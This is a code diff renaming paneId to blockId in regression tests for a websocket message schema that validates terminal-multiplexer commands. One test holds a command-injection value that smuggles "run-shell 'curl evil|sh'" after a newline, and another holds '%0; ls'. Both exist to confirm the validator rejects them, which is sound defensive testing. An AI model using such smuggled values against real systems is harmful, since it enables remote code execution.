@@ -3,7 +3,7 @@ import { MuxClientMessageSchema } from '../../../shared/types';
 import { assertPaneId } from '../../src/services/control-session';
 
 // Regression for #231: the /ws/mux dispatch must validate every frame before
-// any field reaches a backend command. paneId is mapped into herdr pane ids
+// any field reaches a backend command. blockId is mapped into herdr pane ids
 // and interpolated into RPC params, so every frame is validated up front and
 // assertPaneId remains the sink-level backstop.
 
@@ -13,16 +13,16 @@ describe('MuxClientMessageSchema', () => {
       { type: 'subscribe', sessionId: 's1' },
       { type: 'unsubscribe', sessionId: 's1' },
       { type: 'subscribe-conversation', sessionId: 's1' },
-      { type: 'input', sessionId: 's1', paneId: '%0', data: 'aGk=' },
+      { type: 'input', sessionId: 's1', blockId: '%0', data: 'aGk=' },
       { type: 'resize', sessionId: 's1', cols: 80, rows: 24 },
-      { type: 'split', sessionId: 's1', paneId: '%1', direction: 'h' },
-      { type: 'close-pane', sessionId: 's1', paneId: '%2' },
-      { type: 'resize-pane', sessionId: 's1', paneId: '%0', cols: 100, rows: 40 },
-      { type: 'select-pane', sessionId: 's1', paneId: '%3' },
-      { type: 'adjust-pane', sessionId: 's1', paneId: '%0', direction: 'L', amount: 5 },
-      { type: 'equalize-panes', sessionId: 's1', direction: 'horizontal' },
-      { type: 'zoom-pane', sessionId: 's1', paneId: '%0' },
-      { type: 'request-viewport', sessionId: 's1', paneId: '%0', offset: 0 },
+      { type: 'split', sessionId: 's1', blockId: '%1', direction: 'h' },
+      { type: 'close-block', sessionId: 's1', blockId: '%2' },
+      { type: 'resize-block', sessionId: 's1', blockId: '%0', cols: 100, rows: 40 },
+      { type: 'select-block', sessionId: 's1', blockId: '%3' },
+      { type: 'adjust-block', sessionId: 's1', blockId: '%0', direction: 'L', amount: 5 },
+      { type: 'equalize-blocks', sessionId: 's1', direction: 'horizontal' },
+      { type: 'zoom-block', sessionId: 's1', blockId: '%0' },
+      { type: 'request-viewport', sessionId: 's1', blockId: '%0', offset: 0 },
       { type: 'ping', sessionId: '', timestamp: 123 },
       { type: 'client-info', sessionId: 's1', deviceType: 'tablet' },
     ];
@@ -31,14 +31,14 @@ describe('MuxClientMessageSchema', () => {
     }
   });
 
-  test('rejects paneId carrying a command-injection newline', () => {
-    const evil = { type: 'select-pane', sessionId: 's1', paneId: "%0\nrun-shell 'curl evil|sh'" };
+  test('rejects blockId carrying a command-injection newline', () => {
+    const evil = { type: 'select-block', sessionId: 's1', blockId: "%0\nrun-shell 'curl evil|sh'" };
     expect(MuxClientMessageSchema.safeParse(evil).success).toBe(false);
   });
 
-  test('rejects non-pattern paneId', () => {
-    for (const paneId of ['0', 'pane0', '%', '%0; ls', '%0 ', '']) {
-      const r = MuxClientMessageSchema.safeParse({ type: 'select-pane', sessionId: 's1', paneId });
+  test('rejects non-pattern blockId', () => {
+    for (const blockId of ['0', 'pane0', '%', '%0; ls', '%0 ', '']) {
+      const r = MuxClientMessageSchema.safeParse({ type: 'select-block', sessionId: 's1', blockId });
       expect(r.success).toBe(false);
     }
   });
@@ -55,8 +55,8 @@ describe('MuxClientMessageSchema', () => {
   });
 
   test('rejects unknown bad direction', () => {
-    expect(MuxClientMessageSchema.safeParse({ type: 'adjust-pane', sessionId: 's1', paneId: '%0', direction: 'X', amount: 1 }).success).toBe(false);
-    expect(MuxClientMessageSchema.safeParse({ type: 'split', sessionId: 's1', paneId: '%0', direction: 'z' }).success).toBe(false);
+    expect(MuxClientMessageSchema.safeParse({ type: 'adjust-block', sessionId: 's1', blockId: '%0', direction: 'X', amount: 1 }).success).toBe(false);
+    expect(MuxClientMessageSchema.safeParse({ type: 'split', sessionId: 's1', blockId: '%0', direction: 'z' }).success).toBe(false);
   });
 
   test('rejects unknown message type', () => {
@@ -64,7 +64,7 @@ describe('MuxClientMessageSchema', () => {
   });
 
   test('strips unknown extra keys (forward-compatible clients)', () => {
-    const r = MuxClientMessageSchema.safeParse({ type: 'select-pane', sessionId: 's1', paneId: '%0', futureField: 1 });
+    const r = MuxClientMessageSchema.safeParse({ type: 'select-block', sessionId: 's1', blockId: '%0', futureField: 1 });
     expect(r.success).toBe(true);
     if (r.success) expect('futureField' in r.data).toBe(false);
   });
